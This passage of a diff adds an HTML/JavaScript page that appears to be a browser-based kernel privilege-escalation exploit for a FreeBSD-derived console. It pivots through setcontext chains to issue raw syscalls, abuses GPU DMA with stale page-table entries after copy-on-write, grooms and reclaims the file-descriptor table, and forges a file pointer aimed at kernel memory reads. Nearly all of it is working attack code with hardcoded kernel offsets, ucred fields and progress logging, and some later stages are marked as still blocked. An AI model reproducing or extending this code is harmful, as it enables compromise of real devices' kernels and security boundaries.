+        wr64(UCB+0xa0n, capR12B); wr64(UCB+0xa8n, capR13B);
+        wr64(UCB+0xb0n, capR14B); wr64(UCB+0xb8n, capR15B);
+        wr64(UCB+0xe0n, BB(cand));          /* rip = candidate */
+        wr64(UCB+0xe8n, 0x43n); wr64(UCB+0xf0n, 0x202n); wr64(UCB+0xf8n, SP);
+        wr64(UCB+0x100n, 0x3bn); wr64(UCB+0x108n, 0x480n);
+        wr64(UCB+0x110n, 0x10000n); wr64(UCB+0x118n, 0x20001n);
+        wr32(Number(UCB)+0xc4, 0x1b0013); wr32(Number(UCB)+0xd4, 0x3b003b);
+        wr(callable+0x08, Number(UCB)); wr(callable+0x10, Number(setcontextB));
+        emit('P1262-GADT','rva=0x'+GADT.toString(16)+' cand=0x'+cand.toString(16)+(GCONF?' CONFIRM':''));
+        try{ face.family='p1262g'; }catch(e){}
+        emit('P1262-GADT-RET','cand returned (NOT pop_rax;ret)');
+        emit('DONE','p1262-gadt'); return;
+      }
+      /* GPU command page and victim: MAP_FIXED at fixed VAs (avoids rax reads). */
+      var GPUVA=0x640000000n;       /* PR#415 p12CopyMapVa  // VERIFY free VA */
+      var CMDVA=GPUVA, IBDVA=GPUVA+0x80n, SUBVA=GPUVA+0x100n, TSVA=GPUVA+0x140n;
+      var SRCVA=GPUVA+0x1000n, DSTVA=GPUVA+0x1200n;
+      var VICTIMVA=0x2000200000n;   /* albatrosify victim VA  // VERIFY free VA */
+      /* syscall numbers (STABLE) */
+      var S_close=6, S_open=5, S_mlock=203, S_nanosleep=240, S_pwrite=476, S_mmap=477,
+          S_shm_open=482, S_ftruncate=480, S_dup=41, S_fcntl=92, S_ioctl=54, S_mprotect=74,
+          S_read=3, S_write=4, S_getpid=20, S_getuid=24, S_geteuid=25, S_pipe2=687;
+      /* kernel constants (STABLE, verbatim) */
+      var K_PAY0=0x20007ffffffffffn, K_PAY1=0x4000000001fffffn;
+      var K_FD_STRIDE=0x30n;
+      var K_file_fcred=0x10n, K_file_fops=0x08n, K_file_fdata=0x00n, K_file_fflag=0x24n;
+      var K_ucred_uid=0x00n, K_ucred_sceAuthID=0x58n, K_ucred_sceCaps0=0x60n, K_ucred_sceCaps1=0x68n, K_ucred_sceAttr=0x82n;
+      var K_proc_pucred=0x40n, K_proc_pvmspace=0x200n;
+      var K_pipe_peer=0xe0n, K_pipe_pair=0xe8n, K_pipe_sigio=0xd8n;
+      var K_pipebuf_buffer=0x10n;
+      var K_vmspace_pmap=0x2e8n, K_vmspace_vmidA=0x1ecn, K_vmspace_vmidB=0x1fcn;
+      var K_pmap_pml4=0x308n, K_pmap_cr3=0x310n;
+      var K_security_flags=0xffffffff81c94064n, K_pipe_ops=0xffffffff8277f7d0n,
+          K_prison0=0xffffffff82e36fe0n, K_gvmspace=0xffffffff83dea570n;
+      /* PTE masks */
+      var PTE_ADDR=0x000ffffffffff000n, PTE_2M=0x000fffffffffe00000n;
+      var GPU_PTR=0x0000ffffffffffc0n, GPU_LEAF=0x0000000ffffff000n;
+      var GC_IOCTL=0xC0108102, FIOSETOWN=0x8004667c;
+
+      var trigN=0;
+      var famCur='p1260a';
+      var REPACK=parseInt(q('repack','0'),10);
+      var RECAP=parseInt(q('recap','0'),10);
+      var WARM=parseInt(q('warm','16'),10);
+      var PROBE=parseInt(q('probe','0'),10);
+      var DUP2T=parseInt(q('dup2t','0'),10);
+      var RESET=parseInt(q('reset','0'),10);
+      var recapFam='p1260r';
+      function refreshGraph(){
+        /* albatrosify pack_callback_graph_stage shape: zero 192B, write header
+           (G+0=0x100, G+0x10=0) + bucket/observer fields, then G+0x88=F. */
+        for(var gi=0; gi<192; gi+=8) wr(G+gi, 0);
+        wr(G+0x00, 0x100); wr(G+0x10, 0);
+        wr(F+0x00,cffs_vt); wr(F+0x08,G+0x80); wr(F+0x10,0x100); wr(F+0x58,G+0xa8);
+        wr32(F+0x60,0); wr32(F+0x64,512);
+        wr(G+0x18,cffs_vt); wr(G+0x28,0x100);
+        wr32(G+0x30,1); wr32(G+0x34,0); wr32(G+0x38,1);
+        wr(G+0x3c,G+0x80); wr(G+0x50,0); wr(G+0x58,G+0x3c);
+        wr32(G+0x60,0); wr32(G+0x64,512); wr(G+0x70,G+0xa8);
+        wr32(G+0x78,0); wr32(G+0x7c,512); wr(G+0x80,0x100); wr(G+0x88,F);
+        wr32(G+0x98,0); wr32(G+0x9c,1); wr32(G+0xa0,0); wr32(G+0xa4,1);
+        wr(G+0xa8,G+0xb0); wr(G+0xb0,callable-1); wr(G+0xb8,G+0xa8);
+        wr(CFF+0x58,G+0x3c);
+      }
+      function prepSys(sn,a0,a1,a2,a3,a4,a5){
+        if(REPACK) refreshGraph();
+        for(var z=0n; z<0x500n; z+=8n) wr64(UCB+z,0n);
+        wr64(UCB+0x48n, BB(a0)); wr64(UCB+0x50n, BB(a1)); wr64(UCB+0x58n, BB(a2));
+        wr64(UCB+0x60n, BB(a3)); wr64(UCB+0x90n, BB(a3));
+        wr64(UCB+0x68n, BB(a4)); wr64(UCB+0x70n, BB(a5));
+        wr64(UCB+0x78n, BB(sn));
+        wr64(UCB+0x80n, capRbxB); wr64(UCB+0x88n, capRbpB);
+        wr64(UCB+0xa0n, capR12B); wr64(UCB+0xa8n, capR13B);
+        wr64(UCB+0xb0n, capR14B); wr64(UCB+0xb8n, capR15B);
+        wr64(UCB+0xe0n, syscallEntryB);
+        wr64(UCB+0xe8n, 0x43n); wr64(UCB+0xf0n, 0x202n); wr64(UCB+0xf8n, capRspB);
+        wr64(UCB+0x100n, 0x3bn); wr64(UCB+0x108n, 0x480n);
+        wr64(UCB+0x110n, 0x10000n); wr64(UCB+0x118n, 0x20001n);
+        wr32(Number(UCB)+0xc4, 0x1b0013); wr32(Number(UCB)+0xd4, 0x3b003b);
+        wr(callable+0x08, Number(UCB)); wr(callable+0x10, Number(setcontextB));
+      }
+      function setUCat(uc, sn, a0,a1,a2,a3,a4,a5, ripB, rspB){
+        for(var z=0n; z<0x500n; z+=8n) wr64(uc+z,0n);
+        wr64(uc+0x48n, BB(a0)); wr64(uc+0x50n, BB(a1)); wr64(uc+0x58n, BB(a2));
+        wr64(uc+0x60n, BB(a3)); wr64(uc+0x90n, BB(a3));
+        wr64(uc+0x68n, BB(a4)); wr64(uc+0x70n, BB(a5));
+        wr64(uc+0x78n, BB(sn));
+        wr64(uc+0x80n, capRbxB); wr64(uc+0x88n, capRbpB);
+        wr64(uc+0xa0n, capR12B); wr64(uc+0xa8n, capR13B);
+        wr64(uc+0xb0n, capR14B); wr64(uc+0xb8n, capR15B);
+        wr64(uc+0xe0n, ripB);
+        wr64(uc+0xe8n, 0x43n); wr64(uc+0xf0n, 0x202n); wr64(uc+0xf8n, rspB);
+        wr64(uc+0x100n, 0x3bn); wr64(uc+0x108n, 0x480n);
+        wr64(uc+0x110n, 0x10000n); wr64(uc+0x118n, 0x20001n);
+        wr32(Number(uc)+0xc4, 0x1b0013); wr32(Number(uc)+0xd4, 0x3b003b);
+      }
+      function bdupPrep(ncalls){
+        var base=ChainBase;
+        for(var k=0; k<ncalls; k++){
+          var uc=base+BigInt(k)*0x500n;
+          var nxt=base+BigInt(k+1)*0x500n;
+          var last=(k===ncalls-1);
+          var sp=STACKB+BigInt(k)*0x200n;   /* per-bridge slot: setcontext push clobbers [old sp] */
+          if(!last) wr64(sp, setcontextB);
+          setUCat(uc, S_pipe2, last? KB : nxt, 0, 0,0,0,0, syscallEntryB, last? capRspB : sp);
+        }
+        wr(callable+0x08, Number(base)); wr(callable+0x10, Number(setcontextB));
+      }
+      /* PM4 DMA_DATA copy cmd: src -> dst (len bytes). No trigger (called before inline trigger). */
+      function gpuCmd(srcVa,dstVa,len){
+        wr32(Number(GPUVA)+0x00, 0xC0055000);
+        wr32(Number(GPUVA)+0x04, 0x8C00C000);
+        wr64(GPUVA+0x08n, BB(srcVa));
+        wr64(GPUVA+0x10n, BB(dstVa));
+        wr32(Number(GPUVA)+0x18, Number(len));
+        wr32(Number(GPUVA)+0x80, 0xC0023F00);
+        wr64(GPUVA+0x84n, GPUVA);
+        wr32(Number(GPUVA)+0x8c, 7);
+        wr32(Number(GPUVA)+0x100, 0);
+        wr32(Number(GPUVA)+0x104, 1);
+        wr64(GPUVA+0x108n, IBDVA);
+      }
+      /* timespec must be written AFTER the ioctl (submit ioctl writeback can
+         clobber 0x100..0x140), right before nanosleep — mirrors PR#415 setup_wait */
+      function waitPrep(){ wr64(TSVA, 0n); wr64(TSVA+8n, 100000000n); }
+      var rd32at=function(a){ return Number(rd64(a) & 0xffffffffn); };
+
+      emit('P1260-SETUP','Buf=0x'+BufB.toString(16)+' GPU=0x'+GPUVA.toString(16)+' VICTIM=0x'+VICTIMVA.toString(16)+' KB=0x'+KB.toString(16));
+
+      /* batched setcontext chain: pipe2(buf,0) leaves rdi=buf; ret -> [STACK]=setcontext
+         re-enters setcontext(UC_next) for the next syscall inside the SAME trigger. */
+      var BDUP=parseInt(q('bdup','0'),10);
+      var NBATCH=parseInt(q('nbatches','0'),10);
+      var ab2=new ArrayBuffer(0x40000); var buf2=new Float64Array(ab2);
+      victim[0]=buf2; var cB2=rd(B); var ChainBase=BB(rd(cB2+16)); victim[0]=buf;
+      window.__P1260_BUF2=ab2; window.__P1260_BUF2V=buf2;
+      var STACKB=ChainBase+0x30000n;
+      wr64(STACKB, setcontextB);
+
+      /* ---- Milestone 1a: GPU victim setup (fd-reuse avoids rax reads) ---- */
+      /* pipe2 gives known fds -> close -> shm_open/open reuse the freed number */
+      prepSys(S_pipe2, KB, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var pfd0=rd32at(KB), pfd1=rd32at(KB+4n);
+      emit('P1260-PIPE0','fd0='+pfd0+' fd1='+pfd1);
+      if(pfd0===0 && pfd1===0){ emit('P1260-TRIGFAIL','pipe2 wrote no fds — setcontext not firing'); emit('DONE','p1260-trigfail'); return; }
+      prepSys(S_close, pfd0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      prepSys(S_shm_open, 1, 0x202, 0x1ff);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var shmFd=pfd0;
+      prepSys(S_close, pfd1, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      wr64(GCPATH, 0x0063672f7665642fn);   /* "/dev/gc\0" */
+      prepSys(S_open, GCPATH, 2, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var gcFd=pfd1;
+      emit('P1260-GC','shmFd='+shmFd+' gcFd='+gcFd);
+
+      prepSys(S_ftruncate, shmFd, 0x10000, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      /* GPU command page: MAP_FIXED|MAP_SHARED|PROT 0x33 over fixed VA */
+      prepSys(S_mmap, GPUVA, 0x4000, 0x33, 0x11, shmFd, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-GPU-MAP','GPUVA=0x'+GPUVA.toString(16)+' prot=0x33 flags=0x11');
+
+      /* test GPU DMA: src(0x1122334455667788) -> dst, ioctl + nanosleep */
+      wr64(SRCVA, 0x1122334455667788n);
+      wr64(DSTVA, 0n);
+      gpuCmd(SRCVA, DSTVA, 8);
+      prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var d0=rd64(DSTVA);
+      emit('P1260-GPU-DMA','got=0x'+d0.toString(16)+' want=0x1122334455667788');
+
+      /* ---- victim shm: 16 pages (0x40000), MAP_PRIVATE PROT_READ|GPU_READ ---- */
+      prepSys(S_pipe2, KB, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var vfd0=rd32at(KB), vfd1=rd32at(KB+4n);
+      prepSys(S_close, vfd0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      prepSys(S_shm_open, 1, 0x202, 0x1ff);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var vFd=vfd0;
+      prepSys(S_close, vfd1, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-VICTIM-FD','vFd='+vFd);
+
+      prepSys(S_ftruncate, vFd, 0x40000, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      /* fault-in all 16 victim shm pages (0x40000) via 64x pwrite so the GPU DMA
+         never stalls on a sparse hole (14.40 GPU stalls where 14.20 zero-fills) */
+      wr64(ChainBase, 0x4141414141414141n);
+      prepSys(S_pwrite, vFd, ChainBase, 0x40000, 0, 0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-FILL-DONE','1 pwrite 0x40000');
+      /* victim mmap: MAP_FIXED|MAP_PRIVATE, PROT_READ|PROT_GPU_READ=0x11 */
+      prepSys(S_mmap, VICTIMVA, 0x40000, 0x11, 0x12, vFd, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-VICTIM-MAP','va=0x'+VICTIMVA.toString(16)+' prot=0x11 flags=0x12');
+      /* probe: if the victim MAP_FIXED failed (rax, unreadable), this CPU read OOMs */
+      var vprobe=rd64(VICTIMVA);
+      emit('P1260-VICTIM-PROBE','rd=0x'+vprobe.toString(16));
+
+      /* warm GPU PTEs: GPU-read each 16KB victim page -> DST */
+      for(var wk=0; wk<WARM; wk++){
+        if(RECAP>0 && wk>0 && (wk%RECAP)===0){
+          /* refresh cap_rsp from a fresh setjmp: native stack depth drifts (JIT/OSR)
+             after ~90 triggers so the original cap_rsp stops holding cap_rip */
+          for(var ri=0; ri<0xc8; ri+=8) wr(jmp_buf+ri, 0);
+          wr(callable+0x08, jmp_buf); wr(callable+0x10, setjmp_fn);
+          try{ face.family=recapFam; }catch(e){}
+          recapFam=(recapFam==='p1260r')?'p1260s':'p1260r';
+          cap_rip=rd(jmp_buf+0x00); cap_rsp=rd(jmp_buf+0x10);
+          cap_rbx=rd(jmp_buf+0x08); cap_rbp=rd(jmp_buf+0x18);
+          cap_r12=rd(jmp_buf+0x20); cap_r13=rd(jmp_buf+0x28);
+          cap_r14=rd(jmp_buf+0x30); cap_r15=rd(jmp_buf+0x38);
+          capRipB=BB(cap_rip); capRspB=BB(cap_rsp);
+          capRbxB=BB(cap_rbx); capRbpB=BB(cap_rbp);
+          capR12B=BB(cap_r12); capR13B=BB(cap_r13);
+          capR14B=BB(cap_r14); capR15B=BB(cap_r15);
+          emit('P1260-RECAP','wk='+wk+' rip=0x'+cap_rip.toString(16)+' rsp=0x'+cap_rsp.toString(16));
+        }
+        emit('P1260-WARM','wk='+wk+' io');
+        gpuCmd(VICTIMVA + BigInt(wk)*0x4000n, DSTVA, 8);
+        prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-WARM','wk='+wk+' ns');
+        waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      }
+      /* mlock + mprotect(0x13) COW: CPU rewires, GPU PTE stays stale */
+      prepSys(S_mlock, VICTIMVA, 0x40000, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      prepSys(S_mprotect, VICTIMVA, 0x40000, 0x13);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-COW','mlock+mprotect(0x13) done');
+
+      /* ---- Milestone 2: pre-grow fd table past fd 2047 (mass dup) ---- */
+      if(DUP2T){
+        /* dup2(shmFd,4095) = FDDUP_FIXED -> fdgrowtable_exp(newd+1): ONE syscall grows the fd
+           table from 256 to 4096 entries (FreeBSD kern_descrip.c).  Then pipe2 shows the next fd. */
+        emit('P1260-DUP2T','start fdsKB='+rd32at(KB)+','+rd32at(KB+4n));
+        prepSys(90, shmFd, 4095);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-DUP2T','dup2(shmFd,4095) issued');
+        /* pipe2 gets the LOWEST free fd, so it cannot show a successful dup2.  Prove fd 4095
+           exists instead: read(4095, buf, 8) on the shm copy -> buf = GPU page head 0x8C00C000C0055000 */
+        var D2B=ChainBase+0x3F000n;
+        wr64(D2B, 0n);
+        prepSys(S_read, 4095, D2B, 8);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-DUP2T','read(4095,8) -> 0x'+rd64(D2B).toString(16));
+        /* control: read the real shm fd (proves the read-check path + the expected value) */
+        wr64(D2B, 0n);
+        prepSys(S_read, shmFd, D2B, 8);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-DUP2T','control read(shmFd,8) -> 0x'+rd64(D2B).toString(16));
+        /* does dup2 work at all for a SMALL target (100)? (block might be only the big-fd growth) */
+        prepSys(90, shmFd, 100);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        wr64(D2B, 0n);
+        prepSys(S_read, 100, D2B, 8);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-DUP2T','dup2(shmFd,100) read(100) -> 0x'+rd64(D2B).toString(16));
+        prepSys(S_pipe2, KB, 0);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        emit('P1260-DUP2T','pipe2 after dup2 fdsKB='+rd32at(KB)+','+rd32at(KB+4n));
+        emit('DONE','p1260-dup2t2'); return;
+      }
+      emit('P1260-DUP-START','target='+shmFd+' count='+DUPCOUNT+' bdup='+BDUP+' nb='+NBATCH);
+      if(BDUP>0){
+        for(var nb=0; nb<NBATCH; nb++){
+          bdupPrep(BDUP);
+          try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+          emit('P1260-BDUP','b='+(nb+1)+'/'+NBATCH+' calls='+BDUP+' fdsKB='+rd32at(KB)+','+rd32at(KB+4n));
+          /* optional plain (non-chain) trigger after each batch (probe=1): tells whether the
+             trigger itself still fires after the fd-table growth, or only the chain dies */
+          if(PROBE){
+            prepSys(S_getpid, 0, 0, 0, 0, 0, 0);
+            try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+            emit('P1260-PROBE','after b='+(nb+1));
+          }
+        }
+        emit('P1260-BDUP-DONE','batches='+NBATCH+' calls='+BDUP+' fds~'+(NBATCH*BDUP*2));
+      } else {
+        for(var d=0; d<DUPCOUNT; d++){
+          prepSys(S_dup, shmFd, 0);
+          try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+          if((d&3)===3) emit('P1260-DUP','d='+(d+1)+'/'+DUPCOUNT);
+          if(RESET>0 && ((d+1)%RESET)===0){
+            /* ceiling-reset test: fresh setjmp re-capture mid-loop (as RECAP in warm loop) */
+            for(var ri=0; ri<0xc8; ri+=8) wr(jmp_buf+ri, 0);
+            wr(callable+0x08, jmp_buf); wr(callable+0x10, setjmp_fn);
+            try{ face.family=recapFam; }catch(e){}
+            recapFam=(recapFam==='p1260r')?'p1260s':'p1260r';
+            cap_rip=rd(jmp_buf+0x00); cap_rsp=rd(jmp_buf+0x10);
+            cap_rbx=rd(jmp_buf+0x08); cap_rbp=rd(jmp_buf+0x18);
+            cap_r12=rd(jmp_buf+0x20); cap_r13=rd(jmp_buf+0x28);
+            cap_r14=rd(jmp_buf+0x30); cap_r15=rd(jmp_buf+0x38);
+            capRipB=BB(cap_rip); capRspB=BB(cap_rsp);
+            capRbxB=BB(cap_rbx); capRbpB=BB(cap_rbp);
+            capR12B=BB(cap_r12); capR13B=BB(cap_r13);
+            capR14B=BB(cap_r14); capR15B=BB(cap_r15);
+            emit('P1260-RECAP','d='+(d+1)+' rip=0x'+cap_rip.toString(16)+' rsp=0x'+cap_rsp.toString(16));
+          }
+        }
+        emit('P1260-DUP-DONE','dups='+DUPCOUNT);
+      }
+
+      /* free all victim pages, then ONE dup allocates the grown table INTO the freed
+         pages IMMEDIATELY (PR#415 order: ftruncate -> dup -> close) */
+      prepSys(S_ftruncate, vFd, 0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      prepSys(S_dup, shmFd, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      prepSys(S_close, vFd, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-RECLAIM','ftruncate(0)+dup+close done');
+
+      /* ---- Milestone 3: GPU copy-scan each chunk for fd-entry signature ---- */
+      var foundEntries=[];   /* {cOff, off, q0} — page-aligned chunks (DMA must not cross 0x4000) */
+      function scanChunk(cOff, clen){
+        var res=[];
+        for(var off=0n; off+0x18n<=BigInt(clen); off+=8n){
+          var q0v=rd64(DSTVA+off), q8v=rd64(DSTVA+off+8n), q10v=rd64(DSTVA+off+0x10n);
+          if(q8v===K_PAY0 && q10v===K_PAY1){
+            res.push({cOff:cOff, off:Number(off), q0:q0v});
+            if(res.length>=4) break;
+          }
+        }
+        return res;
+      }
+      for(var pi=0; pi<16; pi++){
+        var cOff=pi*0x4000;
+        var cLen=0x2e00;
+        emit('P1260-SCANC','pi='+pi+' off=0x'+cOff.toString(16)+' len=0x'+cLen.toString(16));
+        gpuCmd(VICTIMVA + BigInt(cOff), DSTVA, cLen);
+        prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0);
+        try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+        var hits=scanChunk(cOff, cLen);
+        if(hits.length>0){
+          for(var hi=0; hi<hits.length; hi++){
+            foundEntries.push(hits[hi]);
+            emit('P1260-SCAN','off=0x'+(hits[hi].cOff+hits[hi].off).toString(16)+' fde=0x'+hits[hi].q0.toString(16));
+          }
+        }
+      }
+      emit('P1260-SCAN-DONE','entries='+foundEntries.length);
+      if(foundEntries.length===0){ emit('DONE','p1260-noentry'); return; }
+
+      /* ---- Milestone 4+5: PTE fix + forge + fake-pipe + kernel read ---- */
+      /* The PTE walk (CPU+GPU) and fake-pipe read/write require reading/writing
+         arbitrary kernel memory. In PR#415 those leaks go through fcntl(F_GETFL),
+         whose result lives in rax — the pure setcontext loop cannot read rax
+         (store_rax retired). Everything below is structurally present but GATED
+         on that rax-read; see // VERIFY notes. */
+      emit('P1260-GATED','milestone4+5 gated on fcntl(F_GETFL) rax-read');
+      /* (a) pick an fd candidate from the first found entry.
+             fd N sits at table_base + N*0x30; table_base is 0x1000-aligned and
+             unknown, so try each 4KB hypothesis. // VERIFY */
+      var e0=foundEntries[0];
+      var fdeOff=e0.cOff + e0.off;
+      var fdNum=-1;
+      for(var fk=0; fk<48; fk++){
+        var num=fdeOff - fk*0x1000;
+        if(num>=0 && num<0x30000 && (num % 0x30)===0){
+          var fd=Math.floor(num/0x30);
+          if(fd>=0 && fd<=4095){ fdNum=fd; break; }
+        }
+      }
+      emit('P1260-FDE','e0.cOff=0x'+e0.cOff.toString(16)+' off=0x'+e0.off.toString(16)+' fdeOff=0x'+fdeOff.toString(16)+' fdNum='+fdNum+' fde=0x'+e0.q0.toString(16));
+      if(fdNum<0){ emit('DONE','p1260-nofd'); return; }
+
+      /* (b) mprotect the 16KB page holding the fd entry 0x33 (GPU RW), then
+             GPU-write fde_file = q0-0x14 */
+      var pageBase=VICTIMVA + BigInt(Math.floor(fdeOff/0x4000))*0x4000n;
+      var chunkVa=VICTIMVA + BigInt(e0.cOff);
+      prepSys(S_mprotect, pageBase, 0x4000, 0x33);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var forgedFp=e0.q0 - 0x14n;
+      wr64(SRCVA, forgedFp);
+      gpuCmd(SRCVA, chunkVa + BigInt(e0.off), 8);
+      prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-FORGE','fde_file=0x'+forgedFp.toString(16)+' (realFp-0x14) written via GPU');
+
+      /* (c) fcntl(fd, F_GETFL=3): if CPU sees the forge, returns f_cred low32,
+             else 2. // VERIFY: result is in rax; unreadable in setcontext loop. */
+      prepSys(S_fcntl, fdNum, 3, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-FGETFL','fd='+fdNum+' F_GETFL=3 issued (result in rax, // VERIFY)');
+
+      /* (d) fake-pipe: pipe2 -> FIOSETOWN -> leak pipeFp/pipe/pipe_ops/pipe_pair.
+             Requires fcntl(F_GETFL) leak of f_data/f_ops (rax-read, // VERIFY).
+             Then one arbitrary kernel READ via fake-pipe read() (output buffer). */
+      prepSys(S_pipe2, KB, 0);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var rFd=rd32at(KB), wFd=rd32at(KB+4n);
+      emit('P1260-PIPE2','rfd='+rFd+' wfd='+wFd);
+      /* getpid via getcontext-chained rax capture (arg0 free). // VERIFY:
+         getcontext's own syscall saves rax=0 (its return value), NOT getpid's
+         result — this read is expected to return 0 until a real rax-capture is
+         solved. getcontext libc = getpid+0xf60 (adjacent to setcontext). */
+      var getcontextFn=getpid+0xf60;
+      var UC_R=KB+0x200n;               /* result ucontext buffer (0xD00) */
+      var RSP_CTRL=KB+0x800n;           /* controlled return stack (0x1300) */
+      wr64(RSP_CTRL, BB(getcontextFn));
+      wr64(RSP_CTRL+8n, capRipB);
+      prepSys(S_getpid, UC_R, 0, 0, 0, 0, 0);
+      /* override rip/rsp to run getpid then ret->getcontext(UC_R)->capture rax */
+      wr64(UCB+0xf8n, RSP_CTRL);
+      wr(callable+0x08, Number(UCB)); wr(callable+0x10, Number(setcontextB));
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      var pidVal=Number(rd64(UC_R+0x78n) & 0xffffffffn);   /* rax saved by getcontext */
+      emit('P1260-GETPID','pid=0x'+pidVal.toString(16)+' (getcontext capture, // VERIFY)');
+      /* FIOSETOWN(sigFd, pid) -> allocates pipe sigio */
+      prepSys(S_ioctl, wFd, FIOSETOWN, KB+8n, 0, 0, 0);
+      wr32(Number(KB)+8, pidVal);
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1260a')?'p1260b':'p1260a'; trigN++;
+      emit('P1260-FIOSETOWN','wfd='+wFd+' pid=0x'+pidVal.toString(16));
+      /* // VERIFY: pipe struct leaks (pipeFp/pipe/pipe_ops/pipe_pair) require
+         fcntl(F_GETFL) 32-bit reads at pipeFp+0/+8/+0xe0/+0xe8, whose results
+         are rax. Once a rax-read is solved, resume here. */
+      emit('P1260-KREAD','BLOCKED: needs fcntl(F_GETFL) rax-read for pipe struct leaks');
+
+      emit('DONE','p1260-milestone3');
+      return;
+    } catch(e){ emit('VEX', String(e).slice(0,200)); }
+
+    if(CHURN>0){
+      for(var c=0; c<CHURN; c++){
+        var tmp=[]; for(var j=0; j<20000; j++) tmp.push({a:j,b:j}); tmp=null;
+        if(((c+1)%10)===0) emit('CHURN','c='+(c+1));
+      }
+      emit('GCOK','survived churn='+CHURN);
+    }
+    emit('DONE','p1260-complete');
+    return;
+  }
+}
+emit('NOHIT','iter='+iter+' stage='+stage+' armedHits='+armedHits);
+emit('DONE','p1260-nohit (re-tap the menu button to retry — auto-reload disabled to stop the OOM loop)');
+})();
+</script>
+</body></html>
